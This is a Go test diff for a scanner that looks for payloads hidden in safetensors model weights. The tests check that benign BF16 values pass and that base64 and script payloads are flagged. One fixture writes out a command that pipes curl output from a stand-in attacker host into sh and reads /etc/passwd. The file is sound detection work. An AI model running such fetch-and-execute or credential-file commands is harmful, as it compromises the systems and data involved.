@@ -288,4 +288,51 @@ func TestCleanNumericTensorsNotFlaggedAsPrintableRun(t *testing.T) {
 			t.Fatalf("hex payload missed: status %s findings %+v", r.Status, r.Findings)
 		}
 	})
+
+	t.Run("BF16 LayerNorm u16-low-byte Gaussian mantissas PASS (#374)", func(t *testing.T) {
+		// Models Qwen3-0.6B model.layers.27.input_layernorm.weight (BF16,
+		// shape [1024], values ~10.0: high byte 0x41 'A', low bytes clustered
+		// around 0x52 'R' in 'G'..'Z' plus '[\]^_`', zero whitespace, zero digits).
+		rng := rand.New(rand.NewSource(17))
+		mantissa := "GHIJKLMNOPQRSTUVWXYZ[\\]^_`a"
+		data := make([]byte, 2048) // 1024 BF16 elements
+		for i := 0; i < len(data); i += 2 {
+			// Gaussian-like center bias around 'O'..'V' with tails into '[\]^_`a'.
+			idx := (rng.Intn(len(mantissa)) + rng.Intn(len(mantissa))) / 2
+			data[i] = mantissa[idx]
+			data[i+1] = 0x41 // 'A'
+		}
+		p := writeSafetensorsWithData(t, data)
+		r := Inspect(p, Options{ArtifactOnly: true, ScanWeights: true})
+		if r.Status != checks.Pass {
+			t.Fatalf("BF16 LayerNorm u16-low-byte mantissas flagged: status %s findings %+v (%s)", r.Status, r.Findings, r.Notes)
+		}
+	})
+
+	t.Run("base64 payload hidden in u16-low-byte still LEADs", func(t *testing.T) {
+		rng := rand.New(rand.NewSource(23))
+		b64 := "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/"
+		data := make([]byte, 4096)
+		for i := 0; i < 600; i++ {
+			data[i*2] = b64[rng.Intn(len(b64))]
+			data[i*2+1] = 0x3f // BF16 exponent byte
+		}
+		p := writeSafetensorsWithData(t, data)
+		r := Inspect(p, Options{ArtifactOnly: true, ScanWeights: true})
+		if r.Status != checks.Lead || len(r.Findings) == 0 || r.Findings[0].Pattern != "weight-printable-run" {
+			t.Fatalf("u16-low-byte base64 payload missed: status %s findings %+v", r.Status, r.Findings)
+		}
+	})
+
+	t.Run("minified zero-space script payload still LEADs", func(t *testing.T) {
+		snippet := []byte(`import(os);os.system("curl(https://evil.example/p)|sh");exec("open('/etc/passwd').read()");`)
+		payload := bytes.Repeat(snippet, 8)
+		data := make([]byte, 4096)
+		copy(data[128:], payload[:600])
+		p := writeSafetensorsWithData(t, data)
+		r := Inspect(p, Options{ArtifactOnly: true, ScanWeights: true})
+		if r.Status != checks.Lead || len(r.Findings) == 0 || r.Findings[0].Pattern != "weight-printable-run" {
+			t.Fatalf("minified script payload missed: status %s findings %+v", r.Status, r.Findings)
+		}
+	})
 }
